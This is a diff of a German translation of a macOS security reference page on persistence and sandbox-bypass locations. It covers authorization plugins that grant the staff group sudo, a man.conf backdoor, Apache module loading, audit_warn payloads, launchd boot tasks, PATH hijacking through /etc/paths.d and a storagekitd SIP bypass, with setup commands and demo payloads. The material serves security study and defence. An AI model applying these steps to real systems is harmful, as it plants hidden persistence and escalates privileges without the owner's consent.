+- TCC-Umgehung: ???
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-33"></span>Speicherort
 
 - `/Library/Security/SecurityAgentPlugins/`
-  - Root erforderlich
+  - root-Rechte erforderlich
   - Außerdem muss die Autorisierungsdatenbank so konfiguriert werden, dass sie das Plugin verwendet
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-18"></span><span class="translation-source-anchor" id="description--exploitation-25"></span>Beschreibung und Ausnutzung
 
-Du kannst ein Autorisierungs-Plugin erstellen, das ausgeführt wird, wenn sich ein Benutzer anmeldet, um Persistenz aufrechtzuerhalten. Weitere Informationen zum Erstellen eines solchen Plugins findest du in den vorherigen Writeups (und sei vorsichtig: Ein schlecht geschriebenes Plugin kann dich aussperren, sodass du deinen Mac im Wiederherstellungsmodus bereinigen musst).<sup>[[29]](#references)[[30]](#references)</sup>
+Du kannst ein Autorisierungs-Plugin erstellen, das bei der Anmeldung eines Benutzers ausgeführt wird, um Persistenz zu erreichen. Weitere Informationen zum Erstellen eines solchen Plugins findest du in den oben genannten Artikeln (und sei vorsichtig: Ein schlecht geschriebenes Plugin kann dich aussperren, sodass du deinen Mac im Wiederherstellungsmodus bereinigen musst).<sup>[[29]](#references)[[30]](#references)</sup>
 
 ```objectivec
 // Compile the code and create a real bundle
@@ -2141,13 +2141,13 @@ __attribute__((constructor)) static void run()
 }
 ```
 
-**Verschiebe** das Bundle an den Speicherort, von dem es geladen werden soll:
+**Verschiebe** das Bundle an den Ort, von dem es geladen werden soll:
 
 ```bash
 cp -r CustomAuth.bundle /Library/Security/SecurityAgentPlugins/
 ```
 
-Füge schließlich die **Regel** hinzu, um dieses Plugin zu laden:
+Fügen Sie abschließend die **Regel** hinzu, um dieses Plugin zu laden:
 
 ```bash
 cat > /tmp/rule.plist <<EOF
@@ -2168,33 +2168,33 @@ EOF
 security authorizationdb write com.asdf.asdf < /tmp/rule.plist
 ```
 
-**`evaluate-mechanisms`** teilt dem Autorisierungsframework mit, dass es **einen externen Mechanismus zur Autorisierung aufrufen muss**. Außerdem sorgt **`privileged`** dafür, dass dieser als root ausgeführt wird.
+Der **`evaluate-mechanisms`** teilt dem Autorisierungs-Framework mit, dass es **einen externen Mechanismus zur Autorisierung aufrufen** muss. Außerdem sorgt **`privileged`** dafür, dass dieser als root ausgeführt wird.
 
-Löse es aus mit:
+Löse ihn folgendermaßen aus:
 
 ```bash
 security authorize com.asdf.asdf
 ```
 
-Und dann sollte die **staff-Gruppe sudo**-Zugriff haben (lies `/etc/sudoers`, um dies zu bestätigen).
+Und dann sollte die **staff-Gruppe sudo-Zugriff** haben (zur Bestätigung `/etc/sudoers` lesen).
 
 ### Man.conf
 
-Bericht: [https://theevilbit.github.io/beyond/beyond_0030/](https://theevilbit.github.io/beyond/beyond_0030/)<sup>[[31]](#references)</sup>
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0030/](https://theevilbit.github.io/beyond/beyond_0030/)<sup>[[31]](#references)</sup>
 
-- Nützlich zum Umgehen der sandbox: [🟠](https://emojipedia.org/large-orange-circle)
-  - Dafür musst du jedoch root sein und der Benutzer muss man verwenden
+- Nützlich, um die Sandbox zu umgehen: [🟠](https://emojipedia.org/large-orange-circle)
+  - Dafür musst du jedoch Root sein, und der Benutzer muss man verwenden
 - TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-34"></span>Speicherort
 
 - **`/private/etc/man.conf`**
-  - Erfordert root
-  - **`/private/etc/man.conf`**: Wird immer verwendet, wenn man ausgeführt wird
+  - Root erforderlich
+  - **`/private/etc/man.conf`**: Immer wenn man verwendet wird
 
-#### Beschreibung & Exploit
+#### <span class="translation-source-anchor" id="description--exploit-3"></span>Beschreibung & Exploit
 
-Die Konfigurationsdatei **`/private/etc/man.conf`** legt fest, welche Binärdatei bzw. welches Skript beim Öffnen von man-Dokumentationsdateien verwendet wird. Daher kann der Pfad zur ausführbaren Datei geändert werden, sodass jedes Mal, wenn der Benutzer man zum Lesen von Dokumentation verwendet, eine Backdoor ausgeführt wird.<sup>[[31]](#references)</sup>
+Die Konfigurationsdatei **`/private/etc/man.conf`** legt fest, welches Programm oder Skript zum Öffnen von man-Dokumentationsdateien verwendet wird. Der Pfad zur ausführbaren Datei könnte daher so geändert werden, dass jedes Mal eine Backdoor ausgeführt wird, wenn der Benutzer mit man Dokumentation liest.<sup>[[31]](#references)</sup>
 
 Zum Beispiel in **`/private/etc/man.conf`** festlegen:
 
@@ -2202,7 +2202,7 @@ Zum Beispiel in **`/private/etc/man.conf`** festlegen:
 MANPAGER /tmp/view
 ```
 
-Und erstelle dann `/tmp/view` als:
+Und erstellen Sie anschließend `/tmp/view` wie folgt:
 
 ```bash
 #!/bin/zsh
@@ -2214,28 +2214,28 @@ touch /tmp/manconf
 
 ### Apache2
 
-**Writeup**: [https://theevilbit.github.io/beyond/beyond_0025/](https://theevilbit.github.io/beyond/beyond_0025/)<sup>[[32]](#references)</sup>
+**Bericht**: [https://theevilbit.github.io/beyond/beyond_0025/](https://theevilbit.github.io/beyond/beyond_0025/)<sup>[[32]](#references)</sup>
 
-- Nützlich zum Umgehen der Sandbox: [🟠](https://emojipedia.org/large-orange-circle)
-  - Dafür musst du Root sein und Apache muss laufen
+- Nützlich, um die Sandbox zu umgehen: [🟠](https://emojipedia.org/large-orange-circle)
+  - Dafür sind jedoch root-Rechte erforderlich, und Apache muss laufen
 - TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
   - Httpd hat keine Entitlements
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-35"></span>Speicherort
 
 - **`/etc/apache2/httpd.conf`**
-  - Root erforderlich
+  - root-Rechte erforderlich
   - Auslöser: Wenn Apache2 gestartet wird
 
-#### Beschreibung & Exploit
+#### <span class="translation-source-anchor" id="beschreibung--exploit-4"></span><span class="translation-source-anchor" id="description--exploit-4"></span>Beschreibung & Exploit
 
-Du kannst in `/etc/apache2/httpd.conf` angeben, dass ein Modul geladen werden soll, indem du eine Zeile wie die folgende hinzufügst:<sup>[[32]](#references)</sup>
+Sie können in `/etc/apache2/httpd.conf` angeben, dass ein Modul geladen werden soll, indem Sie eine Zeile wie diese hinzufügen:<sup>[[32]](#references)</sup>
 
 ```bash
 LoadModule my_custom_module /Users/Shared/example.dylib "My Signature Authority"
 ```
 
-Auf diese Weise wird dein kompiliertes Modul von Apache geladen. Dafür musst du es entweder **mit einem gültigen Apple-Zertifikat signieren** oder **dem System ein neues vertrauenswürdiges Zertifikat hinzufügen** und es damit **signieren**.
+Auf diese Weise wird dein kompiliertes Modul von Apache geladen. Du musst es lediglich entweder **mit einem gültigen Apple-Zertifikat signieren** oder **dem System ein neues vertrauenswürdiges Zertifikat hinzufügen** und es **damit signieren**.
 
 Falls nötig, kannst du dann Folgendes ausführen, um sicherzustellen, dass der Server gestartet wird:
 
@@ -2243,7 +2243,7 @@ Falls nötig, kannst du dann Folgendes ausführen, um sicherzustellen, dass der 
 sudo launchctl load -w /System/Library/LaunchDaemons/org.apache.httpd.plist
 ```
 
-Codebeispiel für den Dylb:
+Codebeispiel für Dylb:
 
 ```objectivec
 #include <stdio.h>
@@ -2257,23 +2257,23 @@ static void myconstructor(int argc, const char **argv)
 }
 ```
 
-### BSM audit framework
+### BSM-Audit-Framework
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0031/](https://theevilbit.github.io/beyond/beyond_0031/)<sup>[[33]](#references)</sup>
+Artikel: [https://theevilbit.github.io/beyond/beyond_0031/](https://theevilbit.github.io/beyond/beyond_0031/)<sup>[[33]](#references)</sup>
 
-- Nützlich zum Umgehen der Sandbox: [🟠](https://emojipedia.org/large-orange-circle)
-  - Du musst jedoch root sein, auditd muss laufen und eine Warnung auslösen
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Nützlich, um die Sandbox zu umgehen: [🟠](https://emojipedia.org/large-orange-circle)
+  - Dafür sind jedoch Root-Rechte erforderlich, auditd muss laufen und eine Warnung muss ausgelöst werden
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-36"></span>Speicherort
 
 - **`/etc/security/audit_warn`**
-  - Root erforderlich
+  - Root-Rechte erforderlich
   - **Auslöser**: Wenn auditd eine Warnung erkennt
 
-#### Beschreibung & Exploit
+#### <span class="translation-source-anchor" id="beschreibung--exploit-5"></span><span class="translation-source-anchor" id="description--exploit-5"></span>Beschreibung & Ausnutzung
 
-Immer wenn auditd eine Warnung erkennt, wird das Skript **`/etc/security/audit_warn`** **ausgeführt**. Du könntest also deine Payload dort hinzufügen.<sup>[[33]](#references)</sup>
+Immer wenn auditd eine Warnung erkennt, wird das Skript **`/etc/security/audit_warn`** **ausgeführt**. Du könntest also deine Payload darin ergänzen.<sup>[[33]](#references)</sup>
 
 ```bash
 echo "touch /tmp/auditd_warn" >> /etc/security/audit_warn
@@ -2281,16 +2281,16 @@ echo "touch /tmp/auditd_warn" >> /etc/security/audit_warn
 
 Du könntest mit `sudo audit -n` eine Warnung erzwingen.
 
-### Startup Items
+### <span class="translation-source-anchor" id="startup-items"></span>Startobjekte
 
-> [!CAUTION] > **Dies ist veraltet, daher sollte in diesen Verzeichnissen nichts gefunden werden.**
+> [!CAUTION] > **Dies ist veraltet, daher sollte in diesen Verzeichnissen nichts zu finden sein.**
 
-**StartupItem** ist ein Verzeichnis, das sich entweder unter `/Library/StartupItems/` oder `/System/Library/StartupItems/` befinden sollte. Sobald dieses Verzeichnis angelegt ist, muss es zwei bestimmte Dateien enthalten:
+Das **StartupItem** ist ein Verzeichnis, das sich entweder unter `/Library/StartupItems/` oder unter `/System/Library/StartupItems/` befinden sollte. Sobald dieses Verzeichnis angelegt ist, muss es zwei bestimmte Dateien enthalten:
 
 1. Ein **rc-Skript**: Ein Shell-Skript, das beim Start ausgeführt wird.
 2. Eine **plist-Datei** mit dem Namen `StartupParameters.plist`, die verschiedene Konfigurationseinstellungen enthält.
 
-Stelle sicher, dass sowohl das rc-Skript als auch die Datei `StartupParameters.plist` korrekt im Verzeichnis **StartupItem** abgelegt sind, damit der Startvorgang sie erkennt und verwendet.
+Stelle sicher, dass sowohl das rc-Skript als auch die Datei `StartupParameters.plist` korrekt im **StartupItem**-Verzeichnis abgelegt sind, damit der Startvorgang sie erkennt und verwendet.
 
 {{#tabs}}
 {{#tab name="StartupParameters.plist"}}
@@ -2341,13 +2341,13 @@ RunService "$1"
 ### ~~emond~~
 
 > [!CAUTION]
-> Ich kann diese Komponente auf meinem macOS nicht finden. Weitere Informationen findest du daher im Writeup.
+> Ich kann diese Komponente auf meinem macOS nicht finden. Weitere Informationen enthält der ausführliche Bericht.
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0023/](https://theevilbit.github.io/beyond/beyond_0023/)<sup>[[34]](#references)</sup>
+Ausführlicher Bericht: [https://theevilbit.github.io/beyond/beyond_0023/](https://theevilbit.github.io/beyond/beyond_0023/)<sup>[[34]](#references)</sup>
 
-**emond** wurde von Apple eingeführt und ist ein Logging-Mechanismus, der unterentwickelt oder möglicherweise aufgegeben wirkt, aber weiterhin zugänglich ist. Für einen Mac-Administrator ist dieser obskure Dienst kaum von Nutzen, könnte jedoch Threat Actors als unauffällige Persistenzmethode dienen, die den meisten macOS-Admins wahrscheinlich nicht auffällt.<sup>[[34]](#references)</sup>
+**emond** wurde von Apple eingeführt und ist ein Protokollierungsmechanismus, der unausgereift oder möglicherweise aufgegeben zu sein scheint, aber weiterhin zugänglich ist. Für Mac-Administratoren ist dieser wenig bekannte Dienst zwar nicht besonders nützlich, doch Bedrohungsakteure könnten ihn als unauffällige Persistenzmethode nutzen, die den meisten macOS-Administratoren wahrscheinlich nicht auffallen würde.<sup>[[34]](#references)</sup>
 
-Für alle, die von seiner Existenz wissen, ist es einfach, eine bösartige Nutzung von **emond** zu erkennen. Der LaunchDaemon des Systems für diesen Dienst sucht in einem einzelnen Verzeichnis nach auszuführenden Skripten. Zur Überprüfung kann folgender Befehl verwendet werden:
+Wer von seiner Existenz weiß, kann eine böswillige Nutzung von **emond** leicht erkennen. Der LaunchDaemon des Systems für diesen Dienst sucht in einem einzigen Verzeichnis nach auszuführenden Skripten. Zur Überprüfung kann der folgende Befehl verwendet werden:
 
 ```bash
 ls -l /private/var/db/emondClients
@@ -2355,33 +2355,33 @@ ls -l /private/var/db/emondClients
 
 ### ~~XQuartz~~
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0018/](https://theevilbit.github.io/beyond/beyond_0018/)<sup>[[3]](#references)</sup>
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0018/](https://theevilbit.github.io/beyond/beyond_0018/)<sup>[[3]](#references)</sup>
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-37"></span>Speicherort
 
 - **`/opt/X11/etc/X11/xinit/privileged_startx.d`**
-  - Root erforderlich
+  - Root-Rechte erforderlich
   - **Auslöser**: Mit XQuartz
 
-#### Beschreibung & Exploit
+#### <span class="translation-source-anchor" id="beschreibung--exploit-6"></span><span class="translation-source-anchor" id="description--exploit-6"></span>Beschreibung & Exploit
 
-XQuartz ist **in macOS nicht mehr installiert**. Weitere Informationen findest du im Writeup.<sup>[[3]](#references)</sup>
+XQuartz ist **nicht mehr in macOS installiert**. Weitere Informationen findest du in der ausführlichen Beschreibung.<sup>[[3]](#references)</sup>
 
 ### ~~kext~~
 
 > [!CAUTION]
-> Die Installation eines kext ist so kompliziert, selbst als Root, dass sie ohne Exploit nicht als praktische Sandbox-Umgehungs- oder Persistenztechnik gilt.
+> Die Installation einer kext ist selbst mit Root-Rechten so kompliziert, dass sie ohne einen Exploit nicht als praktikable Technik für einen Sandbox-Ausbruch oder zur Aufrechterhaltung des Zugriffs gilt.
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-38"></span>Speicherort
 
-Um ein KEXT als Autostart-Element zu installieren, muss es **an einem der folgenden Speicherorte installiert werden**:
+Damit eine KEXT als Autostart-Element installiert werden kann, muss sie **an einem der folgenden Speicherorte installiert sein**:
 
 - `/System/Library/Extensions`
-  - In das Betriebssystem OS X integrierte KEXT-Dateien.
+  - KEXT-Dateien, die in das Betriebssystem OS X integriert sind.
 - `/Library/Extensions`
-  - Von Drittanbieter-Software installierte KEXT-Dateien
+  - KEXT-Dateien, die von Drittanbietersoftware installiert wurden.
 
-Die aktuell geladenen kext-Dateien kannst du mit folgendem Befehl auflisten:
+Die derzeit geladenen kext-Dateien kannst du wie folgt auflisten:
 
 ```bash
 kextstat #List loaded kext
@@ -2391,42 +2391,42 @@ kextunload /path/to/kext.kext
 kextunload -b com.apple.driver.ExampleBundle
 ```
 
-Weitere Informationen zu [**Kernel Extensions finden Sie in diesem Abschnitt**](macos-security-and-privilege-escalation/mac-os-architecture/index.html#i-o-kit-drivers).
+Weitere Informationen zu [**Kernel-Erweiterungen finden Sie in diesem Abschnitt**](macos-security-and-privilege-escalation/mac-os-architecture/index.html#i-o-kit-drivers).
 
 ### ~~amstoold~~
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0029/](https://theevilbit.github.io/beyond/beyond_0029/)<sup>[[35]](#references)</sup>
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0029/](https://theevilbit.github.io/beyond/beyond_0029/)<sup>[[35]](#references)</sup>
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-39"></span>Speicherort
 
 - **`/usr/local/bin/amstoold`**
-  - Root erforderlich
+  - Root-Rechte erforderlich
 
-#### Beschreibung & Exploitation
+#### <span class="translation-source-anchor" id="beschreibung--exploitation-4"></span><span class="translation-source-anchor" id="description--exploitation-26"></span>Beschreibung & Ausnutzung
 
-Anscheinend verwendete die `plist` aus `/System/Library/LaunchAgents/com.apple.amstoold.plist` diese Binary und stellte dabei einen XPC service bereit ... das Problem war, dass die Binary nicht existierte. Man konnte also dort etwas ablegen und wenn der XPC service aufgerufen wurde, wurde die eigene Binary aufgerufen.<sup>[[35]](#references)</sup>
+Offenbar verwendete `plist` aus `/System/Library/LaunchAgents/com.apple.amstoold.plist` diese Binärdatei und stellte dabei einen XPC-Dienst bereit ... Allerdings existierte die Binärdatei nicht. Man konnte also dort eine eigene Binärdatei platzieren, die beim Aufruf des XPC-Dienstes ausgeführt wurde.<sup>[[35]](#references)</sup>
 
-Ich kann das in meinem macOS nicht mehr finden.
+Ich kann das auf meinem macOS nicht mehr finden.
 
 ### ~~xsanctl~~
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0015/](https://theevilbit.github.io/beyond/beyond_0015/)<sup>[[36]](#references)</sup>
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0015/](https://theevilbit.github.io/beyond/beyond_0015/)<sup>[[36]](#references)</sup>
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-40"></span>Speicherort
 
 - **`/Library/Preferences/Xsan/.xsanrc`**
-  - Root erforderlich
-  - **Auslöser**: Wenn der Service ausgeführt wird (selten)
+  - Root-Rechte erforderlich
+  - **Auslöser**: Wenn der Dienst ausgeführt wird (selten)
 
-#### Beschreibung & Exploit
+#### <span class="translation-source-anchor" id="beschreibung--exploit-7"></span><span class="translation-source-anchor" id="description--exploit-7"></span>Beschreibung & Ausnutzung
 
-Anscheinend wird dieses Skript nicht sehr häufig ausgeführt und ich konnte es in meinem macOS nicht einmal finden. Weitere Informationen finden Sie daher im Writeup.<sup>[[36]](#references)</sup>
+Offenbar wird dieses Skript nur sehr selten ausgeführt, und ich konnte es auf meinem macOS nicht einmal finden. Wenn Sie mehr erfahren möchten, lesen Sie die ausführliche Beschreibung.<sup>[[36]](#references)</sup>
 
 ### ~~/etc/rc.common~~
 
-> [!CAUTION] > **Dies funktioniert nicht in aktuellen MacOS-Versionen**
+> [!CAUTION] > **Dies funktioniert in modernen macOS-Versionen nicht**
 
-Hier können ebenfalls **Befehle abgelegt werden, die beim Start ausgeführt werden.** Beispiel eines regulären rc.common-Skripts:
+Hier können auch **Befehle platziert werden, die beim Systemstart ausgeführt werden.** Beispiel eines regulären rc.common-Skripts:
 
 ```bash
 #
@@ -2523,19 +2523,19 @@ RunService ()
 
 ### launchd-Boot-Tasks
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0034/](https://theevilbit.github.io/beyond/beyond_0034/)<sup>[[40]](#references)</sup>
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0034/](https://theevilbit.github.io/beyond/beyond_0034/)<sup>[[40]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: [🔴](https://emojipedia.org/large-red-circle) (Root erforderlich)
-- Root erforderlich, außerdem je nach Pfad entweder ein **SIP bypass** oder die Berechtigung **`kTCCServiceSystemPolicySysAdminFiles`**/Full Disk Access
+- Nützlich, um die Sandbox zu umgehen: [🔴](https://emojipedia.org/large-red-circle) (Root-Rechte erforderlich)
+- Root-Rechte sind erforderlich, außerdem entweder ein **SIP-Bypass** oder die Berechtigung **`kTCCServiceSystemPolicySysAdminFiles`**/Full Disk Access, je nach Pfad
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-41"></span>Speicherort
 
-`launchd` bettet in seinem Abschnitt **`__TEXT,__config`** eine plist ein, die frühe „Boot-Tasks“ beschreibt. Mehrere darin referenzierte Skripte/Binärdateien sind standardmäßig **nicht** vorhanden und können von einem Angreifer erstellt werden:
+`launchd` enthält in seinem Abschnitt **`__TEXT,__config`** eine eingebettete plist, die frühe „Boot-Tasks“ beschreibt. Mehrere davon verweisen auf Skripte/Binärdateien, die standardmäßig **nicht** vorhanden sind und von einem Angreifer erstellt werden können:
 
-- SIP-bypass-Gruppe: **`/Library/Apple/usr/libexec/finish_demo_restore`**, **`/private/var/install/shutdown_installer_tasks`**, **`/private/var/install/deferred_install`**
-- TCC/FDA-Gruppe: **`/etc/rc.server`**, **`/etc/rc.cdrom`**, **`/etc/rc.netboot`** (`rc.netboot` ist erst ab Sequoia vorhanden)
+- SIP-Bypass-Gruppe: **`/Library/Apple/usr/libexec/finish_demo_restore`**, **`/private/var/install/shutdown_installer_tasks`**, **`/private/var/install/deferred_install`**
+- TCC/FDA-Gruppe: **`/etc/rc.server`**, **`/etc/rc.cdrom`**, **`/etc/rc.netboot`** (`rc.netboot` ist nur unter Sequoia+ bereits vorhanden)
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-19"></span><span class="translation-source-anchor" id="description--exploitation-27"></span>Beschreibung und Ausnutzung
 
 Gib die eingebettete Task-Tabelle aus, um zu sehen, welche Dateien `launchd` ausführt und welche Schlüssel unterstützt werden (`Program`, `ProgramArguments`, `PerformAfterUserspaceReboot`, `RequireSuccess`…):
 
@@ -2544,26 +2544,26 @@ otool -X -s __TEXT __config /sbin/launchd | awk '{print $2 $3 $4 $5}' | \
   xxd -r -p | hexdump -v -e '1/4 "%08x"' -e '"\n"' | xxd -r -p
 ```
 
-Das Erstellen einer der referenzierten Dateien (z. B. `/etc/rc.server`) veranlasst `launchd`, sie beim nächsten Neustart im Userspace auszuführen. Die nützlichsten Einträge sind durch SIP eingeschränkt oder erfordern TCC SysAdminFiles/Full Disk Access. Daher handelt es sich um eine Technik auf Root-Ebene, die beim Neustart ausgelöst wird.<sup>[[40]](#references)</sup>
+Das Erstellen einer der referenzierten Dateien (z. B. `/etc/rc.server`) bewirkt, dass `launchd` sie beim nächsten Neustart (im Userspace) ausführt. Die nützlichsten Einträge werden durch SIP geschützt oder erfordern TCC SysAdminFiles/Full Disk Access. Daher ist dies eine Technik auf Root-Ebene, die durch einen Neustart ausgelöst wird.<sup>[[40]](#references)</sup>
 
 ### ~~NVRAM (`apple-trusted-trampoline`)~~
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0035/](https://theevilbit.github.io/beyond/beyond_0035/)<sup>[[41]](#references)</sup>
+Beschreibung: [https://theevilbit.github.io/beyond/beyond_0035/](https://theevilbit.github.io/beyond/beyond_0035/)<sup>[[41]](#references)</sup>
 
-Die Boot-Aufgabe `rc.trampoline` führt beim Booten eine **Plattform-Binärdatei (von Apple signiert)** aus, die in der NVRAM-Variable `apple-trusted-trampoline` gespeichert ist, aber **nur, wenn das Boot-Arg `rc.trampoline=1` gesetzt und SIP deaktiviert ist** (mit einer Größenbeschränkung von ca. 390&nbsp;KB und der Einschränkung, dass die Ausführung blockierend oder schnell zurückkehrend sein muss). Da **Root-Rechte + deaktiviertes SIP + eine von Apple signierte Payload** erforderlich sind, ist diese Technik für Persistenz in der Praxis im Grunde ungeeignet und wird hier nur der Vollständigkeit halber aufgeführt.<sup>[[41]](#references)</sup>
+Die Boot-Task `rc.trampoline` führt beim Booten ein **Plattform-Binary (von Apple signiert)** aus, das in der NVRAM-Variablen `apple-trusted-trampoline` gespeichert ist, jedoch **nur, wenn das Boot-Argument `rc.trampoline=1` gesetzt und SIP deaktiviert ist** (mit einer Größenbeschränkung von ~390&nbsp;KB und der Anforderung, zu blockieren oder schnell zurückzukehren). Da dies **Root-Rechte + deaktiviertes SIP + eine von Apple signierte Payload** erfordert, ist es für Persistenz in der Praxis im Wesentlichen ungeeignet und wird hier nur der Vollständigkeit halber aufgeführt.<sup>[[41]](#references)</sup>
 
-### /etc/paths und /etc/paths.d (PATH-Hijack)
+### <span class="translation-source-anchor" id="etcpaths-und-etcpathsd-path-hijack"></span><span class="translation-source-anchor" id="etcpaths-and-etcpathsd-path-hijack"></span>/etc/paths und /etc/paths.d (PATH-Hijacking)
 
-- Nützlich zum Umgehen der Sandbox: [🔴](https://emojipedia.org/large-red-circle) (zum Schreiben sind Root-Rechte erforderlich)
+- Nützlich, um die Sandbox zu umgehen: [🔴](https://emojipedia.org/large-red-circle) (zum Schreiben sind Root-Rechte erforderlich)
 - Root-Rechte erforderlich
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-42"></span>Speicherort
 
-- **`/etc/paths`** und **`/etc/paths.d/*`** — werden von **`path_helper`** gelesen (aufgerufen aus `/etc/zprofile`), um den standardmäßigen `PATH` beim Login zu erstellen.
+- **`/etc/paths`** und **`/etc/paths.d/*`** — werden von **`path_helper`** gelesen (aufgerufen aus `/etc/zprofile`), um beim Login den standardmäßigen `PATH` zu erstellen.
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-20"></span><span class="translation-source-anchor" id="description--exploitation-28"></span>Beschreibung und Ausnutzung
 
-Beide gehören Root. Wird ein vom Angreifer kontrolliertes Verzeichnis an den Anfang gesetzt (durch Bearbeiten von `/etc/paths` oder Ablegen einer Datei in `/etc/paths.d/`), erscheint dieses Verzeichnis früh im `PATH` jeder neuen Login-Shell. Dadurch **überschattet** eine schädliche Binärdatei mit dem Namen eines gängigen Befehls (`ls`, `git`, …) die echte Datei und wird ausgeführt, sobald das Opfer den Befehl das nächste Mal aufruft.
+Beide gehören Root. Wird ein vom Angreifer kontrolliertes Verzeichnis vorangestellt (durch Bearbeiten von `/etc/paths` oder Ablegen einer Datei in `/etc/paths.d/`), erscheint dieses Verzeichnis früh im `PATH` jeder neuen Login-Shell. Dadurch **verdeckt** ein bösartiges Binary, das wie ein gängiger Befehl benannt ist (`ls`, `git`, …), den echten Befehl und wird ausgeführt, wenn das Opfer ihn das nächste Mal aufruft.
 
 ```bash
 # e.g. Homebrew already ships a /etc/paths.d entry; an attacker drops their own
@@ -2571,35 +2571,35 @@ echo "/private/tmp/evil" | sudo tee /etc/paths.d/00-evil
 # -> /private/tmp/evil is prepended to PATH for new login shells
 ```
 
-### storagekitd SIP Bypass (CVE-2024-44243)
+### <span class="translation-source-anchor" id="storagekitd-sip-bypass-cve-2024-44243"></span>storagekitd-SIP-Umgehung (CVE-2024-44243)
 
-Write-up: [https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/](https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/)<sup>[[46]](#references)</sup>
+Analyse: [https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/](https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/)<sup>[[46]](#references)</sup>
 
-- Nützlich, um die sandbox zu umgehen: [🔴](https://emojipedia.org/large-red-circle) (root erforderlich)
-- Root erforderlich; das Ergebnis **umgeht SIP**. Betroffen sind macOS-Versionen **15.0–15.1**, behoben in **15.2**
+- Nützlich zur Umgehung der Sandbox: [🔴](https://emojipedia.org/large-red-circle) (erfordert Root-Rechte)
+- Root-Rechte erforderlich; das Ergebnis **umgeht SIP**. Betroffen sind macOS **15.0–15.1**; behoben in **15.2**
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="speicherort-41"></span><span class="translation-source-anchor" id="location-43"></span>Speicherort
 
 - Ein Dateisystem-Bundle in **`/Library/Filesystems/`** ablegen.
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-21"></span><span class="translation-source-anchor" id="description--exploitation-29"></span>Beschreibung und Ausnutzung
 
-`storagekitd` besitzt die Berechtigung **`com.apple.rootless.install.heritable`** und startete die Binärdateien von Dateisystem-Bundles mit dieser SIP-umgehenden Fähigkeit **vererbt**. Durch das Einschleusen eines bösartigen Dateisystem-Bundles konnte ein Angreifer Code mit SIP-Umgehung ausführen, um **persistente Kernel-Erweiterungen** zu installieren oder in SIP-geschützte `LaunchDaemon`-Verzeichnisse zu schreiben — eine Persistenz, die normale Schutzmaßnahmen übersteht und aushebelt.<sup>[[46]](#references)</sup> Apple hat das Problem in macOS Sequoia 15.2 behoben.
+`storagekitd` besitzt das Entitlement **`com.apple.rootless.install.heritable`** und startete die Binärdateien von Dateisystem-Bundles so, dass diese die Fähigkeit zur SIP-Umgehung **erbten**. Durch das Platzieren eines bösartigen Dateisystem-Bundles konnte ein Angreifer Code unter Umgehung von SIP ausführen, um **persistente Kernel-Erweiterungen** zu installieren oder in SIP-geschützte `LaunchDaemon`-Verzeichnisse zu schreiben — eine Persistenz, die bestehen bleibt und normale Schutzmechanismen aushebelt.<sup>[[46]](#references)</sup> Apple behob dies in macOS Sequoia 15.2.
 
 ### sudo-Plugins (/etc/sudo.conf)
 
-Write-up: [On Writing Sudo Plugins (sigma-star)](https://blog.sigma-star.io/2025/07/on-writing-sudo-plugins/)<sup>[[51]](#references)</sup>
+Analyse: [Über das Schreiben von Sudo-Plugins (sigma-star)](https://blog.sigma-star.io/2025/07/on-writing-sudo-plugins/)<sup>[[51]](#references)</sup>
 
-- Nützlich, um die sandbox zu umgehen: [🔴](https://emojipedia.org/large-red-circle) (root erforderlich, um `/etc/sudo.conf` zu schreiben)
-- Root erforderlich für die Installation; das Plugin wird dann **bei jedem Aufruf von `sudo`** ausgeführt (setuid-root-Kontext)
+- Nützlich zur Umgehung der Sandbox: [🔴](https://emojipedia.org/large-red-circle) (erfordert Root-Rechte, um `/etc/sudo.conf` zu beschreiben)
+- Root-Rechte zur Installation erforderlich; das Plugin wird danach bei **jedem Aufruf von `sudo`** ausgeführt (im Setuid-Root-Kontext)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="speicherort-42"></span><span class="translation-source-anchor" id="location-44"></span>Speicherort
 
